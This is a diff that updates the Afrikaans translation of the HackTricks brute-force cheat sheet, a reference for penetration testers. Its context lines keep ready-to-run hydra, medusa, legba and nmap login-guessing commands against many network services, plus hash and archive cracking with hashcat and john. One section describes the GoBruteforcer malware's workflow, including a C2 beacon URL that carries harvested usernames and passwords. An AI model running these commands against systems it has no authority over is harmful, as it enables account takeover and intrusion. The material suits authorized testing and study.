@@ -1,10 +1,10 @@
-# Brute Force - CheatSheet
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>Brute Force - Kitsgids
 
 {{#include ../banners/hacktricks-training.md}}
 
-## Standaardbewyse
+## <span class="translation-source-anchor" id="standaardbewyse"></span><span class="translation-source-anchor" id="default-credentials"></span>Verstekaanmeldbesonderhede
 
-**Soek op Google** vir verstekbewyse van die tegnologie wat gebruik word, of **probeer hierdie skakels**:
+**Soek op google** na die verstekaanmeldbesonderhede van die tegnologie wat gebruik word, of **probeer hierdie skakels**:
 
 - [**https://github.com/ihebski/DefaultCreds-cheat-sheet**](https://github.com/ihebski/DefaultCreds-cheat-sheet)
 - [**http://www.phenoelit.org/dpl/dpl.html**](http://www.phenoelit.org/dpl/dpl.html)
@@ -19,9 +19,9 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## **Skep jou eie woordeboeke**
+## <span class="translation-source-anchor" id="skep-jou-eie-woordeboeke"></span><span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**Skep jou eie woordelyste**
 
-Vind soveel moontlik inligting oor die teiken en genereer ’n pasgemaakte woordeboek. Gereedskap wat kan help:
+Vind soveel moontlik inligting oor die teiken en stel ’n pasgemaakte woordelys saam. Hulpmiddels wat kan help:
 
 ### Crunch
 
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### Webwerfgebaseerde woordlyste
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>Webwerfgebaseerde woordlyste
 
 ```bash
 # Cewl gets words from the victims page
@@ -59,7 +59,7 @@ python3 cupp.py -h
 
 ### [Wister](https://github.com/cycurity/wister)
 
-’n wordlist-generatorinstrument waarmee jy ’n stel woorde kan verskaf en verskeie variasies daarvan kan skep, wat ’n unieke en ideale wordlist oplewer om vir ’n spesifieke teiken te gebruik.
+’n Hulpmiddel om woordlyste te genereer wat jou toelaat om ’n stel woorde te verskaf en verskeie variasies van daardie woorde te skep, sodat jy ’n unieke en ideale woordlys vir ’n spesifieke teiken kan saamstel.
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### Wordlists
+### <span class="translation-source-anchor" id="wordlists"></span>Woordlyste
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -95,17 +95,17 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## Internetwye bruteforcer-werkvloei (lesse uit Go-gebaseerde skandeerders)
+## <span class="translation-source-anchor" id="internetwye-bruteforcer-werkvloei-lesse-uit-go-gebaseerde-skandeerders"></span><span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>Werkvloei vir internetwye brute-force-aanvalle (lesse uit Go-gebaseerde skandeerders)
 
-Die volgende gedrag is in die skandeerwerkvloei van die GoBruteforcer-malware waargeneem; die presiese waardes is steekproefspesifiek.<sup>[[1]](#references)</sup>
+Die volgende gedrag is in die skanderingswerkvloei van die GoBruteforcer-wanware waargeneem; die presiese waardes is spesifiek vir die voorbeeld.<sup>[[1]](#references)</sup>
 
-- Handhaaf **argitektuur-ingestelde worker pools** (byvoorbeeld 95 gelyktydige workers op `x86_64/arm64`, 85 op `i686`, 35 op `armv5tel` en by verstek 50 op ander argitekture), kontroleer aktiewe workers elke sekonde en begin plaasvervangers wanneer die aantal onder die teiken daal; elke worker hanteer hoogstens een teiken-IP voordat dit afsluit.
-- Genereer **willekeurige openbare IPv4-adresse**, maar laat ooglopende nie-roeteerbare en uitgesoekte operateur-vermyde reekse weg: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, wolk-intensiewe `/8`s (`3/15/16/56`) en DoD-geassosieerde `/8`s (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
-- **Toets die dienspoort** met ’n kort tydsbeperking (~2s) voordat **cleartext-logins** probeer word (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin oor HTTP/80), en gebruik ’n **klein ingeboude credential-lys** as die C2-credential-ophaling misluk.
-- **Exfiltreer treffers** met klein HTTP GET-beacons soos `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (dienskodes soos `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), terwyl ’n algemene blaaier-User-Agent hergebruik word om in die verkeer op te gaan.
-- **phpMyAdmin spray** kan ongeveer 80 waarskynlike paaie met `GET /index.php?lang=en` brute-force, PMA-merkers opspoor (`pmahomme`-tema/`phpmyadmin.css`/`navigation.php`) en `codemirror.css?v=X.Y.Z` ontleed om die auth-metode te kies: weergawes `<4.9` aanvaar GET-parameters `pma_username`/`pma_password`; weergawes `>=4.9` gebruik POST met `server=1`, CSRF `token` en dieselfde credentials.
+- Handhaaf **werkerpoele wat vir die argitektuur aangepas is** (byvoorbeeld 95 gelyktydige werkers op `x86_64/arm64`, 85 op `i686`, 35 op `armv5tel`, en by verstek 50 op ander argitekture), kontroleer aktiewe werkers elke sekonde en skep plaasvervangers wanneer die getal onder die teiken daal; elke werker hanteer hoogstens een teiken-IP voordat dit afsluit.
+- Genereer **ewekansige openbare IPv4-adresse**, maar sluit ooglopend nie-roeteerbare reekse en uitgesoekte reekse wat die operateur vermy uit: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, wolkintensiewe `/8`-reekse (`3/15/16/56`) en `/8`-reekse wat met die DoD verband hou (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
+- **Toets die dienspoort** met ’n kort tydsbeperking (~2s) voordat **aanmeldings in gewone teks** probeer word (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin oor HTTP/80), en gebruik ’n **klein ingeboude lys aanmeldbesonderhede** as die ophaal van aanmeldbesonderhede vanaf die C2 misluk.
+- **Stuur suksesvolle treffers uit** via klein HTTP GET-seine soos `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (dienskodes soos `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), terwyl ’n algemene blaaier-User-Agent hergebruik word om nie op te val nie.
+- **phpMyAdmin-bespuiting** kan ongeveer 80 waarskynlike paaie met `GET /index.php?lang=en` deur brute force toets, PMA-merkers opspoor (`pmahomme`-tema/`phpmyadmin.css`/`navigation.php`) en `codemirror.css?v=X.Y.Z` ontleed om die verifikasiemetode volgens weergawe te kies: weergawes `<4.9` aanvaar GET-parameters `pma_username`/`pma_password`; weergawes `>=4.9` gebruik POST met `server=1`, ’n CSRF-`token` en dieselfde aanmeldbesonderhede.
 
-## Dienste
+## <span class="translation-source-anchor" id="services"></span>Dienste
 
 Alfabeties volgens diensnaam gerangskik.
 
@@ -127,7 +127,7 @@ msf> run
 nmap --script ajp-brute -p 8009 <IP>
 ```
 
-### AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM en Solace)
+### <span class="translation-source-anchor" id="amqp-activemq-rabbitmq-qpid-joram-and-solace"></span>AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM en Solace)
 
 ```bash
 legba amqp --target localhost:5672 --username admin --password data/passwords.txt [--amql-ssl]
@@ -156,7 +156,7 @@ msf> use auxiliary/scanner/couchdb/couchdb_login
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 5984 http-get /
 ```
 
-### Docker Registry
+### <span class="translation-source-anchor" id="docker-registry"></span>Docker-register
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/wordlists/password.lst 10.10.10.10 -s 5000 https-get /v2/
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### HTTP Generiese Brute
+### <span class="translation-source-anchor" id="http-generiese-brute"></span><span class="translation-source-anchor" id="http-generic-brute"></span>Generiese HTTP-brute-force
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### HTTP Basic Auth
+### <span class="translation-source-anchor" id="http-basic-auth"></span>HTTP-basiese verifikasie
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -197,16 +197,16 @@ legba http.ntlm1 --domain example.org --workstation client --username admin --pa
 legba http.ntlm2 --domain example.org --workstation client --username admin --password wordlists/passwords.txt --target https://localhost:8888/
 ```
 
-### HTTP - POST-vorm
+### <span class="translation-source-anchor" id="http---post-form"></span>HTTP - Post-vorm
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb  http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V
 # Use https-post-form mode for https
 ```
 
-Vir http**s** moet jy verander van "http-post-form" na "**https-post-form"
+Vir http**s** moet jy van "http-post-form" na "**https-post-form"** verander.
 
-### **HTTP - CMS --** (W)ordpress, (J)oomla or (D)rupal or (M)oodle
+### <span class="translation-source-anchor" id="http---cms--wordpress-joomla-or-drupal-or-moodle"></span><span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** (W)ordpress, (J)oomla of (D)rupal of (M)oodle
 
 ```bash
 cmsmap -f W/J/D/M -u a -p a https://wordpress.com
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-Om **oracle_login** saam met **patator** te gebruik, moet jy die volgende **installeer**:
+Om **oracle_login** met **patator** te gebruik, moet jy die volgende **installeer**:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[Vanlyn OracleSQL hash bruteforce](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**weergawes 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** en **11.2.0.3**):
+[Vanlyn OracleSQL-hash-brutekragaanval](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**weergawes 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** en **11.2.0.3**):
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-Jy kan die `.deb`-pakket aflaai om dit vanaf [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/) te installeer.
+Jy kan die `.deb`-pakket vir installasie aflaai vanaf [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-Vir die gedrag van die Rexec-diens wat met wagwoorde geverifieer word, sien [Pentesting Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
+Vir die gedrag van die Rexec-diens met wagwoordverifikasie, sien [Penetrasietoetsing van Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-Vir trusted-host-verifikasie en terminaltoegang, sien [Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
+Vir vertroude-gasheer-verifikasie en terminaaltoegang, sien [Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-Vir vertroude-gasheer-verifikasie en afstandopdragte, sien [Pentesting Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
+Vir vertroudegasheerstawing en afstandsopdragte, sien [Penetrasietoetsing van Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -517,13 +517,13 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### Swak SSH-sleutels / Debian voorspelbare PRNG
+#### <span class="translation-source-anchor" id="swak-ssh-sleutels--debian-voorspelbare-prng"></span><span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>Swak SSH-sleutels / Debian se voorspelbare PRNG
 
-Sommige stelsels het bekende foute in die ewekansige saad wat gebruik word om kriptografiese materiaal te genereer. Dit kan die keyspace drasties verklein, sodat dit met nutsprogramme soos [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute) met brute force deurgesoek kan word. Voorafgegenereerde versamelings swak sleutels is ook beskikbaar, soos [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
+Sommige stelsels het bekende gebreke in die ewekansige saad wat gebruik word om kriptografiese materiaal te genereer. Dit kan die sleutelruimte drasties verklein, sodat dit met brute force aangeval kan word met nutsmiddels soos [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Voorafgegenereerde stelle swak sleutels is ook beskikbaar, soos [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
 
-### STOMP (ActiveMQ, RabbitMQ, HornetQ and OpenMQ)
+### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP (ActiveMQ, RabbitMQ, HornetQ en OpenMQ)
 
-Die STOMP-teksprotokol is ’n wyd gebruikte boodskapprotokol wat **naatlose kommunikasie en interaksie met gewilde boodskapry-dienste moontlik maak**, soos RabbitMQ, ActiveMQ, HornetQ en OpenMQ. Dit bied ’n gestandaardiseerde en doeltreffende manier om boodskappe uit te ruil en verskeie boodskapbewerkings uit te voer.
+Die STOMP-teksprotokol is ’n wydgebruikte boodskapprotokol wat **naatlose kommunikasie en interaksie met gewilde boodskapwagrydienste moontlik maak**, soos RabbitMQ, ActiveMQ, HornetQ en OpenMQ. Dit bied ’n gestandaardiseerde en doeltreffende manier om boodskappe uit te ruil en verskeie boodskapbewerkings uit te voer.
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
@@ -570,23 +570,23 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## Lokaal
+## <span class="translation-source-anchor" id="lokaal"></span><span class="translation-source-anchor" id="local"></span>Plaaslik
 
-### Aanlyn cracking-databasisse
+### <span class="translation-source-anchor" id="aanlyn-cracking-databasisse"></span><span class="translation-source-anchor" id="online-cracking-databases"></span>Aanlyn kraakdatabasisse
 
-- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 & SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 with/without ESS/SSP and with any challenge's value)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashes, WPA2 captures, and archives MSOffice, ZIP, PDF...)
-- [https://crackstation.net/](https://crackstation.net) (Hashes)
+- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 en SHA1)
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 met/sonder ESS/SSP en met enige uitdaging se waarde)
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (hashes, WPA2-opnames en argiewe MSOffice, ZIP, PDF...)
+- [https://crackstation.net/](https://crackstation.net) (hashes)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (Hashes and file hashes)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes)
+- [https://gpuhash.me/](https://gpuhash.me) (hashes en lêerhashes)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (hashes)
+- [https://www.cmd5.org/](https://www.cmd5.org) (hashes)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Kyk hierna voordat jy probeer om 'n Hash met brute force te kraak.
+Gaan hierdie na voordat jy probeer om ’n hash met brute force te kraak.
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### Known plaintext zip attack
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>Aanval op ZIP met bekende klaarteks
 
-Gebruik [`bkcrack`](https://github.com/kimci86/bkcrack) teen **ZipCrypto**-inskrywings wanneer jy minstens 12 grepe van die stroom voor enkripsie ken, insluitend 8 aaneenlopende grepe. ’n Gestoorde inskrywing stel die oorspronklike lêergrepe as daardie stroom bloot. Vir ’n DEFLATE-inskrywing is dit nie genoeg om bloot die oorspronklike lêer te ken nie: die aanval vereis ooreenstemmende saamgeperste grepe, wat van die kompressor en instellings afhang. `bkcrack` herwin interne sleutels; die oorspronklike wagwoord hoef nie herwin te word nie.<sup>[[16]](#references)[[17]](#references)</sup> Sien [ZIP tricks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) vir strukturele ZIP-triage.
+Gebruik [`bkcrack`](https://github.com/kimci86/bkcrack) teen **ZipCrypto**-inskrywings wanneer jy minstens 12 grepe van die datastroom voor enkripsie ken, insluitend 8 aaneenlopende grepe. ’n Gestoorde inskrywing stel die oorspronklike lêer se grepe as daardie datastroom beskikbaar. Vir ’n DEFLATE-inskrywing is dit nie genoeg om bloot die oorspronklike lêer te ken nie: die aanval vereis ooreenstemmende saamgeperste grepe, wat van die kompressor en sy instellings afhang. `bkcrack` herwin interne sleutels; die herwinning van die oorspronklike wagwoord is opsioneel.<sup>[[16]](#references)[[17]](#references)</sup> Sien [ZIP-truuks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) vir strukturele ZIP-ondersoek.
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -644,9 +644,9 @@ sudo apt-get install qpdf
 qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 ```
 
-### PDF-eienaarwagwoord
+### <span class="translation-source-anchor" id="pdf-owner-password"></span>PDF-eienaarwagwoord
 
-Om ’n PDF-eienaarwagwoord te crack, kyk hier: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+Om ’n PDF-eienaarwagwoord te kraak, kyk hier: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### NTLM cracking
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>NTLM-kraak
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -688,9 +688,9 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 ./tgsrepcrack.py wordlist.txt 1-MSSQLSvc~sql01.medin.local~1433-MYDOMAIN.LOCAL.kirbi
 ```
 
-### Lucks-beeld
+### <span class="translation-source-anchor" id="lucks-image"></span>Lucks-beeld
 
-#### Metode 1
+#### <span class="translation-source-anchor" id="method-1"></span>Metode 1
 
 Installeer: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### Metode 2
+#### <span class="translation-source-anchor" id="method-2"></span>Metode 2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -712,7 +712,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-Nog ’n Luks BF-tutoriaal: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
+Nog ’n Luks-BF-tutoriaal: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
 
 ### Mysql
 
@@ -722,7 +722,7 @@ Nog ’n Luks BF-tutoriaal: [http://blog.dclabs.com.br/2020/03/bruteforcing-linu
 dbuser:$mysqlna$112233445566778899aabbccddeeff1122334455*73def07da6fba5dcc1b19c918dbd998e0d1f3f9d
 ```
 
-### PGP/GPG private sleutel
+### <span class="translation-source-anchor" id="pgpgpg-private-sleutel"></span><span class="translation-source-anchor" id="pgpgpg-private-key"></span>PGP/GPG-privaat sleutel
 
 ```bash
 gpg2john private_pgp.key #This will generate the hash and save it in a file
@@ -733,16 +733,16 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
-### DPAPI Master Key
+### <span class="translation-source-anchor" id="dpapi-master-key"></span>DPAPI-hoofsleutel
 
-Gebruik [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) en gebruik dan john
+Gebruik [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) en daarna john
 
-### Open Office Wagwoordbeskermde Kolom
+### <span class="translation-source-anchor" id="open-office-wagwoordbeskermde-kolom"></span><span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Open Office-kolom wat met ’n wagwoord beskerm is
 
-As jy ’n xlsx-lêer het met ’n kolom wat met ’n wagwoord beskerm word, kan jy dit ontsluit:
+As jy ’n xlsx-lêer het met ’n kolom wat deur ’n wagwoord beskerm word, kan jy die beskerming verwyder:
 
-- **Laai dit na Google Drive op** en die wagwoord sal outomaties verwyder word
-- Om dit **handmatig te verwyder**:
+- **Laai dit op na Google Drive** en die wagwoord sal outomaties verwyder word
+- Om die beskerming **te verwyder**, doen dit **met die hand**:
 
 ```bash
 unzip file.xlsx
@@ -753,7 +753,7 @@ hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UV
 zip -r file.xls .
 ```
 
-### PFX-sertifikate
+### <span class="translation-source-anchor" id="pfx-certificates"></span>PFX-sertifikate
 
 ```bash
 # From https://github.com/Ridter/p12tool
@@ -762,9 +762,9 @@ zip -r file.xls .
 crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 ```
 
-## Gereedskap
+## <span class="translation-source-anchor" id="gereedskap"></span><span class="translation-source-anchor" id="tools"></span>Hulpmiddels
 
-**Hash-voorbeelde:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
+**Voorbeelde van hashes:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
 ### Hash-identifier
 
@@ -773,24 +773,24 @@ hash-identifier
 > <HASH>
 ```
 
-### Woordelyste
+### <span class="translation-source-anchor" id="woordelyste"></span><span class="translation-source-anchor" id="wordlists-1"></span>Woordlyste
 
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Seclists - Wagwoorde**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
-### **Woordelys-genereringsnutsgoed**
+### <span class="translation-source-anchor" id="woordelys-genereringsnutsgoed"></span><span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Hulpmiddels vir die generering van woordlyste**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Gevorderde keyboard-walk-generator met konfigureerbare basissimbole, keymap en roetes.
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Gevorderde sleutelbordloopgenerator met konfigureerbare basiskarakters, sleutelkaart en roetes.
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
 ```
 
-### John mutation
+### <span class="translation-source-anchor" id="john-mutation"></span>John-mutasie
 
-Lees _**/etc/john/john.conf**_ en konfigureer dit
+Lees _**/etc/john/john.conf**_ en stel dit op.
 
 ```bash
 john --wordlist=words.txt --rules --stdout > w_mutated.txt
@@ -799,21 +799,21 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 ### Hashcat
 
-#### Hashcat-aanvalle
+#### <span class="translation-source-anchor" id="hashcat-attacks"></span>Hashcat-aanvalle
 
-- **Woordelysaanval** (`-a 0`) met rules
+- **Woordlysaanval** (`-a 0`) met reëls
 
-**Hashcat** kom reeds met ’n **vouer wat rules bevat**, maar jy kan [**ander interessante rules hier vind**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
+**Hashcat** kom reeds met ’n **gids wat reëls bevat**, maar jy kan [**ander interessante reëls hier**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules) vind.
 
 ```
 hashcat.exe -a 0 -m 1000 C:\Temp\ntlm.txt .\rockyou.txt -r rules\best64.rule
 ```
 
-#### Verduidelik en profileer rule files
+#### <span class="translation-source-anchor" id="verduidelik-en-profileer-rule-files"></span><span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>Verduidelik en profileer reëllêers
 
-Hashcat-reëls voer opcodes van links na regs uit. Dit is maklik om verkeerd te lees wanneer bewerkings op posisie nul werk: `^e ^h ^t` voeg eers `e`, dan `h`, en dan `t` vooraan by, en verander dus `password` in `thepassword`. Substitusies is hooflettergevoelige greepvergelykings, dus doen ’n reël soos `sa@` niks aan ’n hoofletter-`A` nie. Toets onbekende reëls op verteenwoordigende basiswoorde in kleinletters, hoofletters en gemengde hoof- en kleinletters voordat jy GPU-tyd daaraan bestee.<sup>[[6]](#references)[[9]](#references)</sup>
+Hashcat-reëls voer opkodes van links na regs uit. Dit is maklik om verkeerd te lees wanneer bewerkings by posisie nul plaasvind: `^e ^h ^t` voeg eers `e`, dan `h` en dan `t` vooraan by, en verander dus `password` na `thepassword`. Vervangings is hooflettergevoelige greepvergelykings, so ’n reël soos `sa@` het geen uitwerking op ’n hoofletter-`A` nie. Toets onbekende reëls teen verteenwoordigende basiswoorde in kleinletters, hoofletters en ’n mengsel van die twee voordat jy GPU-tyd daaraan bestee.<sup>[[6]](#references)[[9]](#references)</sup>
 
-[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) kan elke tussenliggende kandidaat wys en die opcode-verspreiding van ’n volledige reëllêer opsom. Statiese opcode-tellings wys of ’n lêer meestal karakters aanheg, vooraan byvoeg, vervang of afkap. Dit bewys nie dat ’n reël ’n wagwoord sal kraak nie, maar help om ’n reëlstel te kies wat by die waargenome wagwoordpatrone van die teikenpopulasie pas.<sup>[[6]](#references)[[9]](#references)</sup>
+[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) kan elke tussenliggende kandidaat wys en die verspreiding van opkodes in ’n volledige reëllêer opsom. Statiese opkodetellings wys of ’n lêer meestal karakters agteraan byvoeg, vooraan byvoeg, vervang of afsny. Dit bewys nie dat ’n reël ’n wagwoord sal kraak nie, maar dit help om ’n reëlstel te kies wat ooreenstem met die waargenome wagwoordpatrone van die teikenpopulasie.<sup>[[6]](#references)[[9]](#references)</sup>
 
